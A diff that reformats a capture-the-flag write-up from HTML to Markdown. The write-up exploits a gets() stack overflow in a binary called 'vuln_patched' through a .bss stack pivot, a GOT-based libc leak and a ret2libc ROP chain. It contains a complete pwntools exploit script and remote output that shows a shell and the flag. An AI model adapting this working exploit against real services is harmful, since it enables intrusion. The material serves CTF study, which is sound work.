@@ -23,11 +23,11 @@ checksec:
 
 ## 1. Initial Analysis
 
-<div class="code">
-<pre><code>vuln_patched: ELF 64-bit LSB executable, x86-64, dynamically linked,
+```text
+vuln_patched: ELF 64-bit LSB executable, x86-64, dynamically linked,
               interpreter ./ld-linux-x86-64.so.2, not stripped
-libc.so.6:    GNU C Library (Ubuntu GLIBC 2.39-0ubuntu8.12)</code></pre>
-</div>
+libc.so.6:    GNU C Library (Ubuntu GLIBC 2.39-0ubuntu8.12)
+```
 
 The binary ships its own loader and libc, and `RUNPATH` is `.`, so the remote
 almost certainly uses those exact files.
@@ -36,30 +36,30 @@ almost certainly uses those exact files.
 
 `main` only sets stdio buffering and calls `portal_gate`:
 
-<div class="code">
-<pre><code><span class="k">void</span> portal_gate(<span class="k">void</span>) {
-    <span class="k">char</span> local_38[<span class="n">48</span>];                 <span class="c">// rbp-0x30</span>
-    puts(<span class="s">"Enter password to open the gate:"</span>);
+```c
+void portal_gate(void) {
+    char local_38[48];                 // rbp-0x30
+    puts("Enter password to open the gate:");
     gets(local_38);
-    printf(<span class="s">"Password '%s' is incorrect!\n"</span>, local_38);
-}</code></pre>
-</div>
+    printf("Password '%s' is incorrect!\n", local_38);
+}
+```
 
 Disassembly of the interesting part:
 
-<div class="code">
-<pre><code>4011a2  puts("Enter password to open the gate:")
+```asm
+4011a2  puts("Enter password to open the gate:")
 4011b1  lea rax,[rbp-0x30]
 4011b5  mov rdi,rax
-4011bd  call gets                    &lt;- unbounded write
+4011bd  call gets                    <- unbounded write
 4011c2  lea rax,[rbp-0x30]
 4011c6  mov rsi,rax
 4011c9  lea rax,"Password '%s' is incorrect!\n"
 4011d0  mov rdi,rax
-4011d8  call printf                  &lt;- arbitrary read of rbp-0x30
+4011d8  call printf                  <- arbitrary read of rbp-0x30
 4011de  leave
-4011df  ret</code></pre>
-</div>
+4011df  ret
+```
 
 Import list is only `puts`, `printf`, `gets`, `setvbuf`. There is no flag
 function: the goal is a shell, so `system`/`execve` from the provided libc.
@@ -76,38 +76,38 @@ a stack pivot.
 
 Relevant globals:
 
-<div class="code">
-<pre><code>0x404000  puts@got        0x404018  setvbuf@got
+```text
+0x404000  puts@got        0x404018  setvbuf@got
 0x404008  printf@got      0x404030  stdout  (copy relocation)
-0x404010  gets@got        0x404040  stdin   (copy relocation)</code></pre>
-</div>
+0x404010  gets@got        0x404040  stdin   (copy relocation)
+```
 
 ## 3. Vulnerability Analysis
 
 `gets(local_38)` writes without a bound into a 48-byte buffer:
 
-<div class="code">
-<pre><code>rbp-0x30  buffer
-rbp+0x00  saved rbp        -&gt; offset 0x30
-rbp+0x08  return address   -&gt; offset 0x38</code></pre>
-</div>
+```text
+rbp-0x30  buffer
+rbp+0x00  saved rbp        -> offset 0x30
+rbp+0x08  return address   -> offset 0x38
+```
 
 No canary, so the saved `rbp` and return address are both attacker data.
 
 The non-obvious primitive is the arbitrary read:
 
-<div class="code">
-<pre><code>return to 0x4011c2 with rbp = 0x404048
-  -&gt; rsi = 0x404048-0x30 = 0x404018 = setvbuf@got
-  -&gt; printf("%s", *(0x404018))  leaks a libc pointer</code></pre>
-</div>
+```text
+return to 0x4011c2 with rbp = 0x404048
+  -> rsi = 0x404048-0x30 = 0x404018 = setvbuf@got
+  -> printf("%s", *(0x404018))  leaks a libc pointer
+```
 
 and the arbitrary write:
 
-<div class="code">
-<pre><code>return to 0x4011b1 with a chosen rbp
-  -&gt; rdi = rbp-0x30 -&gt; gets() writes wherever we point it</code></pre>
-</div>
+```text
+return to 0x4011b1 with a chosen rbp
+  -> rdi = rbp-0x30 -> gets() writes wherever we point it
+```
 
 The catch is the stack. `leave` sets `rsp = rbp`, so if `rbp = 0x404048`,
 then `gets`/`printf` run with their stack inside `.bss`. Two consequences:
@@ -147,47 +147,47 @@ aligned stack.
 The leak is `setvbuf@got`, parsed as the six nonzero bytes between the two
 literal parts of the format string:
 
-<div class="code">
-<pre><code>Password '&lt;6 bytes&gt;' is incorrect!</code></pre>
-</div>
+```text
+Password '<6 bytes>' is incorrect!
+```
 
-<div class="code">
-<pre><code>libc.address = u64(raw.ljust(<span class="n">8</span>, b<span class="s">"\x00"</span>)) - libc.sym[<span class="s">"setvbuf"</span>]</code></pre>
-</div>
+```python
+libc.address = u64(raw.ljust(8, b"\x00")) - libc.sym["setvbuf"]
+```
 
 Validating `libc.address & 0xfff == 0` detects a truncated leak (an embedded
 zero byte) or a libc mismatch. Against the live service the base was
 `0x7f589aa5f000`, confirming the shipped libc:
 
-<div class="code">
-<pre><code>setvbuf  0x88550   ret       0x2882f
+```text
+setvbuf  0x88550   ret       0x2882f
 pop rdi  0x10f78b  system    0x58750
-/bin/sh  0x1cb42f</code></pre>
-</div>
+/bin/sh  0x1cb42f
+```
 
 ## 6. Exploit Development
 
 The ladder is one 3 KB `gets` payload. Offsets are relative to
 `0x404048`:
 
-<div class="code">
-<pre><code>put(<span class="n">0x404048</span>, <span class="n">0x404c00</span>); put(<span class="n">0x404050</span>, leave_ret)  <span class="c"># leak leave -&gt; high rsp</span>
-put(<span class="n">0x404078</span>, <span class="n">0x404800</span>); put(<span class="n">0x404080</span>, leave_ret)  <span class="c"># block1 leave -&gt; high rsp</span>
-put(<span class="n">0x404800</span>, <span class="n">0x404048</span>); put(<span class="n">0x404808</span>, printf_block)
-put(<span class="n">0x404c00</span>, <span class="n">0x404e00</span>); put(<span class="n">0x404c08</span>, gets_block)</code></pre>
-</div>
+```python
+put(0x404048, 0x404c00); put(0x404050, leave_ret)  # leak leave -> high rsp
+put(0x404078, 0x404800); put(0x404080, leave_ret)  # block1 leave -> high rsp
+put(0x404800, 0x404048); put(0x404808, printf_block)
+put(0x404c00, 0x404e00); put(0x404c08, gets_block)
+```
 
 Walk-through:
 
-<div class="code">
-<pre><code>0x404078: pop rbp = 0x404800 ; ret = leave_ret
+```asm
+0x404078: pop rbp = 0x404800 ; ret = leave_ret
    leave: rsp = 0x404800, pop rbp = 0x404048, ret = printf_block
       leak printf with rbp = 0x404048, rsp = 0x404810
    leave: rsp = 0x404048, pop rbp = 0x404c00, ret = leave_ret
       leave: rsp = 0x404c00, pop rbp = 0x404e00, ret = gets_block
          final gets at 0x404dd0, rsp = 0x404c10
-         leave -&gt; chain at 0x404e08</code></pre>
-</div>
+         leave -> chain at 0x404e08
+```
 
 The final chain must sit above the call stack (`0x404e00+`) so the `gets` and
 `printf` frames do not overwrite it.
@@ -204,105 +204,104 @@ Three bugs found while developing this:
 
 ## 7. Final Exploit
 
-<div class="code">
-  <div class="code-cap">exploit.py</div>
-<pre><code><span class="k">import</span> sys
-<span class="k">from</span> pwn <span class="k">import</span> *
-<!-- -->
-<span class="k">def</span> start(argv=[], *a, **kw):
-    <span class="k">if</span> args.GDB:
-        <span class="k">return</span> gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
-    <span class="k">elif</span> args.REMOTE:
-        <span class="k">return</span> remote(sys.argv[<span class="n">1</span>], int(sys.argv[<span class="n">2</span>]), *a, **kw)
-    <span class="k">return</span> process([exe] + argv, *a, **kw)
-<!-- -->
-gdbscript = <span class="s">'''
+```python title="exploit.py"
+import sys
+from pwn import *
+
+def start(argv=[], *a, **kw):
+    if args.GDB:
+        return gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
+    elif args.REMOTE:
+        return remote(sys.argv[1], int(sys.argv[2]), *a, **kw)
+    return process([exe] + argv, *a, **kw)
+
+gdbscript = '''
 init-pwndbg
 set follow-fork-mode parent
 set follow-exec-mode same
 continue
-'''</span>.format(**locals())
-<!-- -->
-exe = <span class="s">'./vuln_patched'</span>
-elf = context.binary = ELF(exe, checksec=<span class="k">False</span>)
-libc = ELF(<span class="s">'./libc.so.6'</span>, checksec=<span class="k">False</span>)
-context.terminal = [<span class="s">'tmux'</span>, <span class="s">'splitw'</span>, <span class="s">'-h'</span>]
-context.log_level = <span class="s">'info'</span>
-<!-- -->
-offset = <span class="n">0x30</span>
-gets_block = <span class="n">0x4011b1</span>
-printf_block = <span class="n">0x4011c2</span>
-leave_ret = <span class="n">0x4011de</span>
-stage = <span class="n">0x404048</span>
-leak_rbp = <span class="n">0x404048</span>
-final_rbp = <span class="n">0x404e00</span>
-<!-- -->
-<span class="k">def</span> build_stage():
-    buf = bytearray(b<span class="s">'\x00'</span> * (<span class="n">0x404c10</span> - stage))
-    <span class="k">def</span> put(addr, val):
+'''.format(**locals())
+
+exe = './vuln_patched'
+elf = context.binary = ELF(exe, checksec=False)
+libc = ELF('./libc.so.6', checksec=False)
+context.terminal = ['tmux', 'splitw', '-h']
+context.log_level = 'info'
+
+offset = 0x30
+gets_block = 0x4011b1
+printf_block = 0x4011c2
+leave_ret = 0x4011de
+stage = 0x404048
+leak_rbp = 0x404048
+final_rbp = 0x404e00
+
+def build_stage():
+    buf = bytearray(b'\x00' * (0x404c10 - stage))
+    def put(addr, val):
         o = addr - stage
-        buf[o:o + <span class="n">8</span>] = p64(val)
-    put(<span class="n">0x404048</span>, <span class="n">0x404c00</span>)
-    put(<span class="n">0x404050</span>, leave_ret)
-    put(<span class="n">0x404078</span>, <span class="n">0x404800</span>)
-    put(<span class="n">0x404080</span>, leave_ret)
-    put(<span class="n">0x404800</span>, leak_rbp)
-    put(<span class="n">0x404808</span>, printf_block)
-    put(<span class="n">0x404c00</span>, final_rbp)
-    put(<span class="n">0x404c08</span>, gets_block)
-    <span class="k">return</span> bytes(buf)
-<!-- -->
-<span class="k">def</span> attempt():
-    <span class="k">global</span> io
+        buf[o:o + 8] = p64(val)
+    put(0x404048, 0x404c00)
+    put(0x404050, leave_ret)
+    put(0x404078, 0x404800)
+    put(0x404080, leave_ret)
+    put(0x404800, leak_rbp)
+    put(0x404808, printf_block)
+    put(0x404c00, final_rbp)
+    put(0x404c08, gets_block)
+    return bytes(buf)
+
+def attempt():
+    global io
     io = start()
-    io.recvuntil(b<span class="s">'gate:\n'</span>)
-    p0 = flat(b<span class="s">'A'</span> * offset, stage + <span class="n">0x30</span>, gets_block)
-    io.send(p0 + b<span class="s">'\n'</span> + build_stage() + b<span class="s">'\n'</span>)
-    <span class="k">for</span> _ <span class="k">in</span> range(<span class="n">2</span>):
-        io.recvuntil(b<span class="s">"Password '"</span>)
-        io.recvuntil(b<span class="s">"' is incorrect!\n"</span>)
-    io.recvuntil(b<span class="s">"Password '"</span>)
-    raw = io.recvuntil(b<span class="s">"' is incorrect!\n"</span>, drop=<span class="k">True</span>)
-    libc.address = u64(raw.ljust(<span class="n">8</span>, b<span class="s">'\x00'</span>)) - libc.sym[<span class="s">'setvbuf'</span>]
-    <span class="k">if</span> libc.address &amp; <span class="n">0xfff</span>:
+    io.recvuntil(b'gate:\n')
+    p0 = flat(b'A' * offset, stage + 0x30, gets_block)
+    io.send(p0 + b'\n' + build_stage() + b'\n')
+    for _ in range(2):
+        io.recvuntil(b"Password '")
+        io.recvuntil(b"' is incorrect!\n")
+    io.recvuntil(b"Password '")
+    raw = io.recvuntil(b"' is incorrect!\n", drop=True)
+    libc.address = u64(raw.ljust(8, b'\x00')) - libc.sym['setvbuf']
+    if libc.address & 0xfff:
         io.close()
-        <span class="k">return</span> <span class="k">False</span>
-    log.success(<span class="s">'libc = %#x'</span> % libc.address)
+        return False
+    log.success('libc = %#x' % libc.address)
     rop = ROP(libc)
     chain = flat(
-        b<span class="s">'\x00'</span> * offset,
-        <span class="n">0</span>,
-        rop.find_gadget([<span class="s">'ret'</span>]).address,
-        rop.find_gadget([<span class="s">'pop rdi'</span>, <span class="s">'ret'</span>]).address,
-        next(libc.search(b<span class="s">'/bin/sh'</span>)),
-        libc.sym[<span class="s">'system'</span>],
+        b'\x00' * offset,
+        0,
+        rop.find_gadget(['ret']).address,
+        rop.find_gadget(['pop rdi', 'ret']).address,
+        next(libc.search(b'/bin/sh')),
+        libc.sym['system'],
     )
-    <span class="k">if</span> b<span class="s">'\n'</span> <span class="k">in</span> chain:
+    if b'\n' in chain:
         io.close()
-        <span class="k">return</span> <span class="k">False</span>
-    io.send(chain + b<span class="s">'\n'</span>)
-    io.recvuntil(b<span class="s">"Password '"</span>)
-    io.recvuntil(b<span class="s">"' is incorrect!\n"</span>)
-    sleep(<span class="n">0</span>.<span class="n">3</span>)
-    io.sendline(b<span class="s">'cat flag.txt; cat /flag.txt; id'</span>)
-    <span class="k">print</span>(io.recvrepeat(<span class="n">2</span>).decode(errors=<span class="s">'replace'</span>))
+        return False
+    io.send(chain + b'\n')
+    io.recvuntil(b"Password '")
+    io.recvuntil(b"' is incorrect!\n")
+    sleep(0.3)
+    io.sendline(b'cat flag.txt; cat /flag.txt; id')
+    print(io.recvrepeat(2).decode(errors='replace'))
     io.interactive()
-    <span class="k">return</span> <span class="k">True</span>
-<!-- -->
-<span class="k">for</span> _ <span class="k">in</span> range(<span class="n">30</span>):
-    <span class="k">try</span>:
-        <span class="k">if</span> attempt():
-            break
-    <span class="k">except</span> EOFError:
-        io.close()</code></pre>
-</div>
+    return True
 
-<div class="code">
-<pre><code>$ python3 exploit.py 34.87.191.188 9001 REMOTE
+for _ in range(30):
+    try:
+        if attempt():
+            break
+    except EOFError:
+        io.close()
+```
+
+```text
+$ python3 exploit.py 34.87.191.188 9001 REMOTE
 [+] libc = 0x7f589aa5f000
 NVR{Re72LibC_1s_n0t_s0_E4syyyyy}
-uid=1001(ctf) gid=1001(ctf) groups=1001(ctf)</code></pre>
-</div>
+uid=1001(ctf) gid=1001(ctf) groups=1001(ctf)
+```
 
 ## 8. Conclusion
 
